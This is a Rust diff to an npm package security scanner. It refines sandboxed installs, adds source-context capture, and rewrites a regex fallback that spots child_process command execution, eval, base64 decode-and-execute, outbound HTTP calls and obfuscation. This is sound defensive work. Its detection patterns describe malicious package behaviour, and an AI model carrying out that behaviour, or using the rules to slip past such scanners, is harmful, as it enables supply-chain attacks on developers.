@@ -13,6 +13,9 @@ use crate::ast_security_analyzer;
 #[derive(Debug, Serialize, Deserialize)]
 pub struct PackageAudit {
     pub package_name: String,
+    /// Version actually installed in the sandbox (from its package.json).
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub version: Option<String>,
     pub has_scripts: bool,
     pub preinstall: Option<String>,
     pub install: Option<String>,
@@ -45,6 +48,10 @@ pub struct SourceCodeIssue {
     pub description: String,
     pub severity: IssueSeverity,
     pub code_snippet: Option<String>,
+    /// Source lines around `line_number`, captured while the file exists
+    /// (sandbox installs replace each other, so it cannot be read later).
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub context: Vec<crate::report::ContextLine>,
 }
 
 #[derive(Debug, Clone, Serialize, Deserialize)]
@@ -73,7 +80,8 @@ pub enum IssueSeverity {
     Critical,
 }
 
-#[derive(Debug, PartialEq, Serialize, Deserialize)]
+/// Ordered from least to most risky, so policies can compare levels.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord, Hash, Serialize, Deserialize)]
 pub enum RiskLevel {
     Safe,
     Low,
@@ -82,7 +90,35 @@ pub enum RiskLevel {
     Critical,
 }
 
+impl std::str::FromStr for RiskLevel {
+    type Err = String;
+
+    fn from_str(s: &str) -> std::result::Result<Self, Self::Err> {
+        match s.to_ascii_lowercase().as_str() {
+            "safe" | "none" => Ok(RiskLevel::Safe),
+            "low" => Ok(RiskLevel::Low),
+            "medium" => Ok(RiskLevel::Medium),
+            "high" => Ok(RiskLevel::High),
+            "critical" => Ok(RiskLevel::Critical),
+            other => Err(format!(
+                "unknown risk level '{other}' (expected safe, low, medium, high or critical)"
+            )),
+        }
+    }
+}
+
 impl RiskLevel {
+    /// Lowercase name used in JSON output and on the command line.
+    pub fn as_str(&self) -> &'static str {
+        match self {
+            RiskLevel::Safe => "safe",
+            RiskLevel::Low => "low",
+            RiskLevel::Medium => "medium",
+            RiskLevel::High => "high",
+            RiskLevel::Critical => "critical",
+        }
+    }
+
     fn color(&self) -> String {
         match self {
             RiskLevel::Safe => "✓ SAFE".green().bold().to_string(),
@@ -97,6 +133,9 @@ impl RiskLevel {
 pub struct SecurityScanner {
     temp_dir: PathBuf,
     package_manager: String,
+    /// Extra arguments for the sandbox install, e.g. the release-age cutoff,
+    /// so the audited version is the same one the real install will pick.
+    sandbox_install_args: Vec<String>,
 }
 
 impl SecurityScanner {
@@ -110,7 +149,19 @@ impl SecurityScanner {
         Ok(Self {
             temp_dir,
             package_manager,
+            sandbox_install_args: Vec::new(),
         })
+    }
+
+    /// Directory the audited packages are installed into.
+    pub fn sandbox_dir(&self) -> &Path {
+        &self.temp_dir
+    }
+
+    /// Pass `args` to every sandbox install (see `sandbox_install_args`).
+    pub fn with_sandbox_install_args(mut self, args: Vec<String>) -> Self {
+        self.sandbox_install_args = args;
+        self
     }
 
     /// Cleanup old audit directories that weren't properly removed
@@ -144,7 +195,7 @@ impl SecurityScanner {
 
     /// Audit a package before installing it
     pub fn audit_package(&self, package: &str) -> Result<PackageAudit> {
-        println!("{}", "🔍 Auditing package security...".cyan().bold());
+        eprintln!("{}", "🔍 Auditing package security...".cyan().bold());
 
         // Install package in temp directory with --ignore-scripts
         let install_result = self.install_in_sandbox(package);
@@ -173,7 +224,7 @@ impl SecurityScanner {
         };
 
         // Scan JavaScript source code
-        println!("{}", "   Scanning source code...".cyan());
+        eprintln!("{}", "   Scanning source code...".cyan());
         if let Some(package_dir) = package_json_path.parent() {
             self.scan_source_code(package_dir, &mut audit);
         }
@@ -199,7 +250,7 @@ impl SecurityScanner {
 
     fn install_in_sandbox_impl(&self, package: &str, verbose: bool) -> Result<()> {
         if verbose {
-            println!("   Installing {} in sandbox...", package.bright_white());
+            eprintln!("   Installing {} in sandbox...", package.bright_white());
         }
 
         // Create a minimal package.json in sandbox to prevent npm from looking in parent dirs
@@ -209,25 +260,23 @@ impl SecurityScanner {
             r#"{"name":"fnpm-sandbox","version":"1.0.0","private":true}"#,
         )?;
 
-        let status = match self.package_manager.as_str() {
-            "npm" => Command::new("npm")
-                .args(["install", package, "--ignore-scripts", "--no-save"])
-                .current_dir(&self.temp_dir) // Execute in sandbox directory
-                .output()?,
-            "pnpm" => Command::new("pnpm")
-                .args(["add", package, "--ignore-scripts"])
-                .current_dir(&self.temp_dir)
-                .output()?,
-            "yarn" => Command::new("yarn")
-                .args(["add", package, "--ignore-scripts"])
-                .current_dir(&self.temp_dir)
-                .output()?,
-            "bun" => Command::new("bun")
-                .args(["add", package, "--ignore-scripts"])
-                .current_dir(&self.temp_dir)
-                .output()?,
+        let (program, base_args): (&str, Vec<&str>) = match self.package_manager.as_str() {
+            "npm" => (
+                "npm",
+                vec!["install", package, "--ignore-scripts", "--no-save"],
+            ),
+            "pnpm" => ("pnpm", vec!["add", package, "--ignore-scripts"]),
+            "yarn" => ("yarn", vec!["add", package, "--ignore-scripts"]),
+            "bun" => ("bun", vec!["add", package, "--ignore-scripts"]),
             _ => return Err(anyhow!("Unsupported package manager for audit")),
         };
+        let status = Command::new(program)
+            .args(&base_args)
+            .args(&self.sandbox_install_args)
+            .env("FNPM_HOOK_ACTIVE", "1")
+            .env("YARN_ENABLE_SCRIPTS", "false")
+            .current_dir(&self.temp_dir) // Execute in sandbox directory
+            .output()?;
 
         if !status.status.success() {
             let stderr = String::from_utf8_lossy(&status.stderr);
@@ -356,6 +405,10 @@ impl SecurityScanner {
 
         let mut audit = PackageAudit {
             package_name: package_name.to_string(),
+            version: json
+                .get("version")
+                .and_then(|v| v.as_str())
+                .map(String::from),
             has_scripts: scripts.is_some(),
             preinstall: None,
             install: None,
@@ -411,6 +464,34 @@ impl SecurityScanner {
 
     /// Scan JavaScript source files for malicious patterns
     fn scan_source_code(&self, package_dir: &Path, audit: &mut PackageAudit) {
+        self.scan_source_code_files(package_dir, audit);
+        self.attach_source_context(audit);
+    }
+
+    /// Fill `context` for every finding while its file still exists.
+    fn attach_source_context(&self, audit: &mut PackageAudit) {
+        let mut cache: HashMap<PathBuf, Vec<String>> = HashMap::new();
+        for issue in audit
+            .source_code_issues
+            .iter_mut()
+            .filter(|i| i.context.is_empty())
+        {
+            let path = Path::new(&issue.file_path);
+            let path = if path.is_absolute() {
+                path.to_path_buf()
+            } else {
+                self.temp_dir.join(path)
+            };
+            let lines = cache.entry(path.clone()).or_insert_with(|| {
+                fs::read_to_string(&path)
+                    .map(|c| c.lines().map(String::from).collect())
+                    .unwrap_or_default()
+            });
+            issue.context = crate::report::context_from_lines(lines, issue.line_number);
+        }
+    }
+
+    fn scan_source_code_files(&self, package_dir: &Path, audit: &mut PackageAudit) {
         // Find all JavaScript files
         if let Ok(entries) = self.walk_directory(package_dir) {
             for file_path in entries {
@@ -422,23 +503,91 @@ impl SecurityScanner {
                         || ext_str == "ts"
                         || ext_str == "tsx"
                     {
-                        // Try AST analysis first
-                        match ast_security_analyzer::analyze_js_file(&file_path) {
-                            Ok(ast_issues) => {
-                                // AST analysis succeeded, use those results (even if empty)
-                                audit.source_code_issues.extend(ast_issues);
-                            }
-                            Err(_) => {
-                                // AST failed (syntax error, minified, etc.), fall back to regex
-                                if let Ok(content) = fs::read_to_string(&file_path) {
-                                    self.analyze_js_file(&file_path, &content, audit);
-                                }
-                            }
-                        }
+                        self.scan_js_file(&file_path, audit);
                     }
                 }
             }
         }
+    }
+
+    /// Analyse one JavaScript/TypeScript file.
+    ///
+    /// - Clean parse: AST findings only (the tree covers the whole file).
+    /// - Parser gave up: the program is empty, so the whole regex fallback runs.
+    /// - Parser recovered: the AST findings are kept, and the regex fallback
+    ///   runs too, because a recovered tree can silently lack code (an invalid
+    ///   character at the top level ends the program there). Only the regex
+    ///   findings for rules the AST also checks are kept, and only on lines where
+    ///   the AST did not already report that rule, so a file that merely has a
+    ///   recoverable error does not pick up the noisier regex-only heuristics.
+    ///
+    /// Both non-clean cases add an `unparseable_source` `Info` finding (no risk
+    /// weight) so reports show that the file was only partly understood.
+    fn scan_js_file(&self, file_path: &Path, audit: &mut PackageAudit) {
+        let Ok(content) = ast_security_analyzer::read_source(file_path) else {
+            return;
+        };
+        let analysis = ast_security_analyzer::analyze_source(
+            &content,
+            file_path.to_string_lossy().to_string(),
+        );
+
+        match analysis.parse {
+            ast_security_analyzer::ParseStatus::Clean => {
+                audit.source_code_issues.extend(analysis.issues);
+            }
+            ast_security_analyzer::ParseStatus::Failed(err) => {
+                self.add_unparseable_source(file_path, &err, false, audit);
+                self.analyze_js_file(file_path, &content, audit);
+            }
+            ast_security_analyzer::ParseStatus::Recovered(err) => {
+                self.add_unparseable_source(file_path, &err, true, audit);
+                let covered: HashSet<(usize, &'static str)> = analysis
+                    .issues
+                    .iter()
+                    .filter_map(|i| ast_rule_category(&i.issue_type).map(|c| (i.line_number, c)))
+                    .collect();
+                let supplement: Vec<SourceCodeIssue> = self
+                    .regex_findings(file_path, &content)
+                    .into_iter()
+                    .filter(|i| match ast_rule_category(&i.issue_type) {
+                        Some(category) => !covered.contains(&(i.line_number, category)),
+                        None => false,
+                    })
+                    .collect();
+                audit.source_code_issues.extend(analysis.issues);
+                audit.source_code_issues.extend(supplement);
+            }
+        }
+    }
+
+    fn add_unparseable_source(
+        &self,
+        file_path: &Path,
+        err: &ast_security_analyzer::ParseError,
+        recovered: bool,
+        audit: &mut PackageAudit,
+    ) {
+        let description = if recovered {
+            format!(
+                "The JavaScript parser recovered from {} syntax error(s) (first: {}); code it skipped was checked with the less precise line-based fallback",
+                err.error_count, err.message
+            )
+        } else {
+            format!(
+                "The JavaScript parser could not parse this file ({}); it was checked with the less precise line-based fallback",
+                err.message
+            )
+        };
+        self.add_source_issue_with_snippet(
+            file_path,
+            err.line_number,
+            "unparseable_source",
+            &description,
+            IssueSeverity::Info,
+            "",
+            &mut audit.source_code_issues,
+        );
     }
 
     /// Recursively walk directory to find all files
@@ -491,9 +640,25 @@ impl SecurityScanner {
 
     /// Internal implementation of JS file analysis
     fn analyze_js_file_impl(&self, file_path: &Path, content: &str, audit: &mut PackageAudit) {
-        let lines: Vec<&str> = content.lines().collect();
+        let findings = self.regex_findings(file_path, content);
+        audit.source_code_issues.extend(findings);
 
-        for (line_num, line) in lines.iter().enumerate() {
+        // After analyzing individual patterns, detect behavioral chains
+        self.detect_behavioral_chains(audit);
+    }
+
+    /// Line-based fallback for files `oxc` cannot (fully) parse.
+    ///
+    /// It is less precise than the AST analyzer, so the command-execution rule
+    /// follows the AST's model as far as text allows: a call is `Critical` only
+    /// when its receiver or callee is bound to `child_process` somewhere in the
+    /// file (see [`ChildProcessAliases`]). `.exec()` on anything else, which is
+    /// overwhelmingly `RegExp.prototype.exec`, is never reported.
+    fn regex_findings(&self, file_path: &Path, content: &str) -> Vec<SourceCodeIssue> {
+        let mut issues = Vec::new();
+        let aliases = ChildProcessAliases::collect(content);
+
+        for (line_num, line) in content.lines().enumerate() {
             let line_number = line_num + 1;
             // Safely truncate to 100 characters respecting UTF-8 boundaries
             let snippet = if line.chars().count() > 100 {
@@ -503,8 +668,8 @@ impl SecurityScanner {
                 line.to_string()
             };
 
-            // Critical patterns
-            if line.contains("eval(") {
+            // Critical patterns. `retrieval(` is not an eval call.
+            if fallback_regexes().eval_call.is_match(line) {
                 self.add_source_issue_with_snippet(
                     file_path,
                     line_number,
@@ -512,7 +677,7 @@ impl SecurityScanner {
                     "Executes arbitrary code - high risk for code injection",
                     IssueSeverity::Critical,
                     &snippet,
-                    audit,
+                    &mut issues,
                 );
             }
 
@@ -544,7 +709,7 @@ impl SecurityScanner {
                     },
                     severity,
                     &snippet,
-                    audit,
+                    &mut issues,
                 );
             }
 
@@ -560,7 +725,7 @@ impl SecurityScanner {
                     "Decodes and executes base64 encoded code - highly suspicious",
                     IssueSeverity::Critical,
                     &snippet,
-                    audit,
+                    &mut issues,
                 );
             }
 
@@ -578,50 +743,35 @@ impl SecurityScanner {
                         "Makes HTTP requests to external servers",
                         IssueSeverity::Warning,
                         &snippet,
-                        audit,
+                        &mut issues,
                     );
                 }
             }
 
-            // Child process execution detection (fallback for files AST couldn't parse)
-            // Strategy: assume .exec() is safe (regex) unless proven dangerous.
-            // Only flag when there is a clear child_process / shell indicator.
-            let mut is_system_exec = false;
-
-            let dangerous_context = line.contains("child_process")
-                || line.contains("shelljs")
-                || line.contains("execa")
-                || (line.contains("require(")
-                    && (line.contains("'child_process") || line.contains("\"child_process")))
-                || (line.contains("import ") && line.contains("child_process"));
-
-            if line.contains("exec(") || line.contains("execSync(") {
-                if dangerous_context {
-                    is_system_exec = true;
-                } else if !line.contains(".exec(") && !line.contains(".execSync(") {
-                    // Standalone exec() / execSync() with no object — likely child_process
-                    is_system_exec = true;
-                }
-                // .exec() on some object without dangerous context → assume regex, skip
+            // Loading child_process mirrors the AST's `child_process_import`
+            // warning (same rule id), so an unparseable file scores like a
+            // parseable one.
+            if fallback_regexes().child_process_load.is_match(line) {
+                self.add_source_issue_with_snippet(
+                    file_path,
+                    line_number,
+                    "Child process import",
+                    "Imports child_process module - can execute system commands",
+                    IssueSeverity::Warning,
+                    &snippet,
+                    &mut issues,
+                );
             }
 
-            // spawn/spawnSync — flag if dangerous context or standalone call (no object)
-            if line.contains("spawn(") || line.contains("spawnSync(") {
-                let is_standalone = !line.contains(".spawn(") && !line.contains(".spawnSync(");
-                if dangerous_context || is_standalone {
-                    is_system_exec = true;
-                }
-            }
-
-            if is_system_exec {
+            if let Some((severity, description)) = command_execution_on_line(line, &aliases) {
                 self.add_source_issue_with_snippet(
                     file_path,
                     line_number,
                     "System command execution",
-                    "Executes system commands - verify the command is safe",
-                    IssueSeverity::Warning,
+                    description,
+                    severity,
                     &snippet,
-                    audit,
+                    &mut issues,
                 );
             }
 
@@ -653,7 +803,7 @@ impl SecurityScanner {
                     },
                     IssueSeverity::Warning,
                     &snippet,
-                    audit,
+                    &mut issues,
                 );
             }
 
@@ -668,7 +818,7 @@ impl SecurityScanner {
                     "Dynamically constructs module paths - could load malicious code",
                     IssueSeverity::Warning,
                     &snippet,
-                    audit,
+                    &mut issues,
                 );
             }
 
@@ -681,13 +831,12 @@ impl SecurityScanner {
                     "Contains excessive hex escapes - possible obfuscation",
                     IssueSeverity::Warning,
                     &snippet,
-                    audit,
+                    &mut issues,
                 );
             }
         }
 
-        // After analyzing individual patterns, detect behavioral chains
-        self.detect_behavioral_chains(audit);
+        issues
     }
 
     /// Detect behavioral attack chains based on pattern combinations
@@ -877,6 +1026,8 @@ impl SecurityScanner {
                 risk_score: 80,
             });
         }
+
+        dedup_chains(&mut audit.behavioral_chains);
     }
 
     /// Add a source code issue with code snippet to the audit
@@ -889,7 +1040,7 @@ impl SecurityScanner {
         description: &str,
         severity: IssueSeverity,
         snippet: &str,
-        audit: &mut PackageAudit,
+        issues: &mut Vec<SourceCodeIssue>,
     ) {
         let relative_path = file_path
             .strip_prefix(&self.temp_dir)
@@ -897,7 +1048,7 @@ impl SecurityScanner {
             .to_string_lossy()
             .to_string();
 
-        audit.source_code_issues.push(SourceCodeIssue {
+        issues.push(SourceCodeIssue {
             file_path: relative_path,
             line_number,
             issue_type: issue_type.to_string(),
@@ -908,6 +1059,7 @@ impl SecurityScanner {
             } else {
                 Some(snippet.to_string())
             },
+            context: Vec::new(),
         });
     }
 
@@ -1318,8 +1470,8 @@ impl SecurityScanner {
             return Err(anyhow!("No dependencies found to audit"));
         }
 
-        println!("{}", "🔍 Auditing installed dependencies...".cyan().bold());
-        println!(
+        eprintln!("{}", "🔍 Auditing installed dependencies...".cyan().bold());
+        eprintln!(
             "   {} {}",
             "Max depth:".bright_black(),
             max_depth.to_string().bright_white()
@@ -1434,8 +1586,8 @@ impl SecurityScanner {
     ) -> Result<TransitiveScanResult> {
         use indicatif::{ProgressBar, ProgressStyle};
 
-        println!("{}", "🔍 Scanning transitive dependencies...".cyan().bold());
-        println!(
+        eprintln!("{}", "🔍 Scanning transitive dependencies...".cyan().bold());
+        eprintln!(
             "   {} {}",
             "Max depth:".bright_black(),
             max_depth.to_string().bright_white()
@@ -1934,7 +2086,7 @@ impl SecurityScanner {
         use std::fs;
         let json = serde_json::to_string_pretty(audit)?;
         fs::write(filename, json)?;
-        println!(
+        eprintln!(
             "{} Detailed report exported to: {}",
             "✅".green(),
             filename.bright_white()
@@ -1951,7 +2103,7 @@ impl SecurityScanner {
         use std::fs;
         let json = serde_json::to_string_pretty(result)?;
         fs::write(filename, json)?;
-        println!(
+        eprintln!(
             "{} Detailed transitive scan report exported to: {}",
             "✅".green(),
             filename.bright_white()
@@ -2164,7 +2316,7 @@ impl SecurityScanner {
         }
 
         fs::write(filename, report)?;
-        println!(
+        eprintln!(
             "{} Detailed transitive scan report exported to: {}",
             "✅".green(),
             filename.bright_white()
@@ -2180,88 +2332,279 @@ impl Drop for SecurityScanner {
     }
 }
 
+/// Keep one chain per type, the highest-scoring one.
+///
+/// Chains are detected after the install scripts and again for every file the
+/// line-based fallback analyses, so the same chain can be found several times;
+/// counting it more than once would inflate the risk score.
+fn dedup_chains(chains: &mut Vec<BehavioralChain>) {
+    let mut kept: Vec<BehavioralChain> = Vec::with_capacity(chains.len());
+    for chain in chains.drain(..) {
+        match kept.iter_mut().find(|k| k.chain_type == chain.chain_type) {
+            Some(existing) if existing.risk_score < chain.risk_score => *existing = chain,
+            Some(_) => {}
+            None => kept.push(chain),
+        }
+    }
+    *chains = kept;
+}
+
+// ---------------------------------------------------------------------------
+// Line-based fallback helpers (files `oxc` cannot fully parse)
+// ---------------------------------------------------------------------------
+
+/// The rule an issue type belongs to, for rules both the AST analyzer and the
+/// line-based fallback check. `None` for fallback-only heuristics.
+fn ast_rule_category(issue_type: &str) -> Option<&'static str> {
+    match issue_type {
+        "command_execution" | "possible_command_execution" | "System command execution" => {
+            Some("command_execution")
+        }
+        "eval_usage" | "eval() usage" => Some("eval_usage"),
+        "dynamic_function" | "Dynamic function creation" => Some("dynamic_function"),
+        "child_process_import" | "Child process import" => Some("child_process_import"),
+        _ => None,
+    }
+}
+
+/// `'child_process'` / `"node:child_process"` / `` `child_process` ``.
+const CP_SPECIFIER: &str = r#"['"`](?:node:)?child_process['"`]"#;
+
+/// `require('child_process')`, its bundler aliases, or `import('child_process')`.
+fn cp_load_pattern() -> String {
+    format!(
+        r"(?:\brequire|\b__require|\b__non_webpack_require__|\bimport)\s*\(\s*{CP_SPECIFIER}\s*\)"
+    )
+}
+
+fn command_methods_pattern() -> String {
+    format!(
+        r"(?:{})\b",
+        ast_security_analyzer::COMMAND_METHODS.join("|")
+    )
+}
+
+struct FallbackRegexes {
+    eval_call: regex::Regex,
+    /// A line that loads child_process (CommonJS, dynamic or ESM import).
+    child_process_load: regex::Regex,
+    /// `require('child_process').exec(`
+    inline_command: regex::Regex,
+    /// `cp = require('child_process')`
+    module_binding: regex::Regex,
+    /// `{ exec, spawn: run } = require('child_process')`
+    destructured_binding: regex::Regex,
+    /// `import <clause> from 'child_process'`
+    esm_import: regex::Regex,
+    /// `exec(` / `spawn(` with no receiver (origin unknown).
+    standalone_command: regex::Regex,
+    /// `.spawn(` / `.spawnSync(` on any receiver.
+    member_spawn: regex::Regex,
+}
+
+fn fallback_regexes() -> &'static FallbackRegexes {
+    static REGEXES: std::sync::OnceLock<FallbackRegexes> = std::sync::OnceLock::new();
+    REGEXES.get_or_init(|| {
+        let load = cp_load_pattern();
+        let methods = command_methods_pattern();
+        let esm_import = format!(r"\bimport\s+([^;'`\x22]*?)\s*from\s*{CP_SPECIFIER}");
+        let build = |pattern: &str| regex::Regex::new(pattern).expect("valid fallback regex");
+        FallbackRegexes {
+            eval_call: build(r"(?:^|[^\w$])eval\s*\("),
+            child_process_load: build(&format!("{load}|{esm_import}")),
+            inline_command: build(&format!(r"{load}\s*(?:\?\.|\.)\s*{methods}\s*\(")),
+            module_binding: build(&format!(r"([A-Za-z_$][\w$]*)\s*=\s*(?:await\s+)?{load}")),
+            destructured_binding: build(&format!(r"\{{([^{{}}]*)\}}\s*=\s*(?:await\s+)?{load}")),
+            esm_import: build(&esm_import),
+            standalone_command: build(r"(?:^|[^\w$.])(?:exec|execSync|spawn|spawnSync)\s*\("),
+            member_spawn: build(r"\.\s*(?:spawn|spawnSync)\s*\("),
+        }
+    })
+}
+
+/// Names bound to `child_process` in a file, found by text search.
+///
+/// This is the fallback's version of the AST symbol table: it only follows
+/// direct bindings (`const cp = require(...)`, destructuring, ESM imports,
+/// `const { exec } = cp`, `const run = cp.exec`), which is enough to tell a
+/// `child_process` call from `regex.exec()` without parsing.
+#[derive(Debug, Default)]
+struct ChildProcessAliases {
+    /// Whether the file loads child_process at all.
+    loads: bool,
+    /// `cp.exec(...)`, `cp['spawn'](...)` for any module alias `cp`.
+    module_call: Option<regex::Regex>,
+    /// `exec(...)` / `run(...)` for any function alias.
+    function_call: Option<regex::Regex>,
+}
+
+impl ChildProcessAliases {
+    fn collect(content: &str) -> Self {
+        let re = fallback_regexes();
+        let mut modules: Vec<String> = Vec::new();
+        let mut functions: Vec<String> = Vec::new();
+
+        for cap in re.module_binding.captures_iter(content) {
+            modules.push(cap[1].to_string());
+        }
+        for cap in re.destructured_binding.captures_iter(content) {
+            functions.extend(command_bindings(&cap[1], ':'));
+        }
+        for cap in re.esm_import.captures_iter(content) {
+            let clause = cap[1].trim();
+            if clause.starts_with("type ") || clause.starts_with("type{") {
+                continue;
+            }
+            let (default_part, named) = match (clause.find('{'), clause.rfind('}')) {
+                (Some(open), Some(close)) if open < close => {
+                    (&clause[..open], Some(&clause[open + 1..close]))
+                }
+                _ => (clause, None),
+            };
+            if let Some(named) = named {
+                functions.extend(command_bindings(named, ' '));
+            }
+            for part in default_part.split(',') {
+                let name = part.trim().trim_start_matches('*').trim();
+                let name = name.strip_prefix("as ").unwrap_or(name).trim();
+                if is_identifier(name) {
+                    modules.push(name.to_string());
+                }
+            }
+        }
+
+        // Second step: names taken from a module alias.
+        if !modules.is_empty() {
+            let alternation = alternation(&modules);
+            let methods = command_methods_pattern();
+            let from_module = regex::Regex::new(&format!(
+                r"\{{([^{{}}]*)\}}\s*=\s*(?:{alternation})\b\s*[;,\n)]"
+            ))
+            .expect("valid alias regex");
+            for cap in from_module.captures_iter(content) {
+                functions.extend(command_bindings(&cap[1], ':'));
+            }
+            let member = regex::Regex::new(&format!(
+                r"([A-Za-z_$][\w$]*)\s*=\s*(?:{alternation})\s*\.\s*({methods})\s*(\()?"
+            ))
+            .expect("valid alias regex");
+            for cap in member.captures_iter(content) {
+                if cap.get(3).is_none() {
+                    functions.push(cap[1].to_string());
+                }
+            }
+        }
+
+        let loads = re.child_process_load.is_match(content);
+        let module_call = (!modules.is_empty()).then(|| {
+            let alternation = alternation(&modules);
+            let methods = command_methods_pattern();
+            regex::Regex::new(&format!(
+                r#"(?:^|[^\w$.])(?:{alternation})\s*(?:(?:\?\.|\.)\s*{methods}|\[\s*['"`]{methods}['"`]\s*\])\s*\("#
+            ))
+            .expect("valid alias regex")
+        });
+        let function_call = (!functions.is_empty()).then(|| {
+            regex::Regex::new(&format!(
+                r"(?:^|[^\w$.])(?:{})\s*\(",
+                alternation(&functions)
+            ))
+            .expect("valid alias regex")
+        });
+
+        Self {
+            loads,
+            module_call,
+            function_call,
+        }
+    }
+}
+
+/// Local names bound to command methods in a destructuring pattern
+/// (`exec, spawn: run`, separator `:`) or an ESM import list
+/// (`exec, spawn as run`, separator ` ` for `as`).
+fn command_bindings(list: &str, separator: char) -> Vec<String> {
+    list.split(',')
+        .filter_map(|entry| {
+            let entry = entry.split('=').next().unwrap_or("").trim();
+            let (key, local) = if separator == ':' {
+                match entry.split_once(':') {
+                    Some((key, local)) => (key.trim(), local.trim()),
+                    None => (entry, entry),
+                }
+            } else {
+                match entry.split_once(" as ") {
+                    Some((key, local)) => (key.trim(), local.trim()),
+                    None => (entry, entry),
+                }
+            };
+            let key = key.trim_matches(|c| c == '\'' || c == '"' || c == '`');
+            (ast_security_analyzer::COMMAND_METHODS.contains(&key) && is_identifier(local))
+                .then(|| local.to_string())
+        })
+        .collect()
+}
+
+fn is_identifier(name: &str) -> bool {
+    let mut chars = name.chars();
+    matches!(chars.next(), Some(c) if c.is_ascii_alphabetic() || c == '_' || c == '$')
+        && chars.all(|c| c.is_ascii_alphanumeric() || c == '_' || c == '$')
+}
+
+fn alternation(names: &[String]) -> String {
+    let mut names: Vec<String> = names.iter().map(|n| regex::escape(n)).collect();
+    names.sort();
+    names.dedup();
+    names.join("|")
+}
+
+/// The command-execution finding of one line, if any.
+///
+/// `Critical` when the call resolves to `child_process` (inline require or a
+/// collected alias), matching the AST's `command_execution`. `Warning` for the
+/// older, weaker heuristics: a receiver-less `exec(` / `spawn(`, shelljs or
+/// execa on the same line, or `.spawn(` in a file that loads child_process.
+/// `.exec()` on an unknown receiver is never reported.
+fn command_execution_on_line(
+    line: &str,
+    aliases: &ChildProcessAliases,
+) -> Option<(IssueSeverity, &'static str)> {
+    let re = fallback_regexes();
+    let resolved = re.inline_command.is_match(line)
+        || aliases
+            .module_call
+            .as_ref()
+            .is_some_and(|r| r.is_match(line))
+        || aliases
+            .function_call
+            .as_ref()
+            .is_some_and(|r| r.is_match(line));
+    if resolved {
+        return Some((
+            IssueSeverity::Critical,
+            "Executes system commands through child_process - verify the command is safe",
+        ));
+    }
+
+    let shell_library =
+        (line.contains("shelljs") || line.contains("execa")) && line.contains("exec(");
+    if re.standalone_command.is_match(line)
+        || shell_library
+        || (aliases.loads && re.member_spawn.is_match(line))
+    {
+        return Some((
+            IssueSeverity::Warning,
+            "Executes system commands - verify the command is safe",
+        ));
+    }
+    None
+}
+
 // ---------------------------------------------------------------------------
 // Supply-chain protections (inspired by pnpm v11):
-//   - minimum_release_age: refuse versions that hit the registry too recently
+//   - minimum_release_age: see `crate::release_age`
 //   - block_exotic_subdeps: refuse non-semver specifiers (git/url/file/etc.)
 // ---------------------------------------------------------------------------
-
-#[derive(Debug)]
-pub struct ReleaseAgeViolation {
-    pub package: String,
-    pub version: String,
-    pub age_minutes: u64,
-    pub required_minutes: u64,
-}
-
-/// Query the npm registry for `package` and verify its resolved version is older
-/// than `min_age_minutes`. Returns `Ok(None)` if the version is old enough, or
-/// `Ok(Some(violation))` if it is too new. Network or parse failures degrade
-/// to `Ok(None)` — fail-open is intentional so offline installs still work, but
-/// the warning helper notifies the user.
-pub fn check_release_age(
-    package: &str,
-    version_spec: &str,
-    min_age_minutes: u64,
-) -> Result<Option<ReleaseAgeViolation>> {
-    if min_age_minutes == 0 {
-        return Ok(None);
-    }
-
-    let url = format!("https://registry.npmjs.org/{}", package);
-    let resp = match reqwest::blocking::Client::new()
-        .get(&url)
-        .timeout(std::time::Duration::from_secs(5))
-        .send()
-    {
-        Ok(r) => r,
-        Err(_) => return Ok(None),
-    };
-
-    if !resp.status().is_success() {
-        return Ok(None);
-    }
-
-    let body: Value = match resp.json() {
-        Ok(v) => v,
-        Err(_) => return Ok(None),
-    };
-
-    // Resolve `version_spec` against `dist-tags` (e.g. "latest") if not a concrete version.
-    let resolved = body
-        .get("dist-tags")
-        .and_then(|t| t.get(version_spec))
-        .and_then(|v| v.as_str())
-        .unwrap_or(version_spec)
-        .to_string();
-
-    let published = match body
-        .get("time")
-        .and_then(|t| t.get(&resolved))
-        .and_then(|v| v.as_str())
-    {
-        Some(s) => s.to_string(),
-        None => return Ok(None),
-    };
-
-    let published_ts = match chrono::DateTime::parse_from_rfc3339(&published) {
-        Ok(t) => t,
-        Err(_) => return Ok(None),
-    };
-    let now = chrono::Utc::now();
-    let age_minutes = (now.timestamp() - published_ts.timestamp()).max(0) as u64 / 60;
-
-    if age_minutes < min_age_minutes {
-        Ok(Some(ReleaseAgeViolation {
-            package: package.to_string(),
-            version: resolved,
-            age_minutes,
-            required_minutes: min_age_minutes,
-        }))
-    } else {
-        Ok(None)
-    }
-}
 
 #[derive(Debug)]
 pub struct ExoticDepViolation {
@@ -2296,7 +2639,7 @@ pub fn check_exotic_subdeps(package_json_path: &Path) -> Result<Vec<ExoticDepVio
     Ok(violations)
 }
 
-fn is_exotic_specifier(spec: &str) -> bool {
+pub fn is_exotic_specifier(spec: &str) -> bool {
     let s = spec.trim();
     if s.is_empty() {
         return false;
@@ -2364,6 +2707,7 @@ mod tests {
     fn empty_audit(name: &str) -> PackageAudit {
         PackageAudit {
             package_name: name.to_string(),
+            version: None,
             has_scripts: false,
             preinstall: None,
             install: None,
@@ -2386,6 +2730,7 @@ mod tests {
             description: "exec call".to_string(),
             severity,
             code_snippet: Some("exec('ls')".to_string()),
+            context: Vec::new(),
         }
     }
 
@@ -2635,6 +2980,271 @@ mod tests {
     }
 
     #[test]
+    fn regex_exec_does_not_raise_risk() {
+        let s = scanner();
+        let tmp = TempDir::new().unwrap();
+        fs::write(
+            tmp.path().join("parse.js"),
+            "const m = (/^copy to (.*)/).exec(line);\n\
+             const w = extractorRegExps.width.exec(root);\n\
+             function f(t2, s3) { return t2.exec(s3); }\n",
+        )
+        .unwrap();
+
+        let mut audit = empty_audit("regex-only");
+        s.scan_source_code(tmp.path(), &mut audit);
+        s.calculate_and_assign_risk(&mut audit);
+        assert!(audit.source_code_issues.is_empty());
+        assert_eq!(audit.risk_level, RiskLevel::Safe);
+    }
+
+    #[test]
+    fn unresolved_exec_in_child_process_file_is_info_only() {
+        let s = scanner();
+        let tmp = TempDir::new().unwrap();
+        // The module reaches `.exec` through a parameter, which the symbol table
+        // does not follow: only the import warning may count towards the risk.
+        fs::write(
+            tmp.path().join("run.js"),
+            "function run(m, c) { return m.exec(c); }\n\
+             run(require('child_process'), 'ls');\n",
+        )
+        .unwrap();
+
+        let mut audit = empty_audit("indirect");
+        s.scan_source_code(tmp.path(), &mut audit);
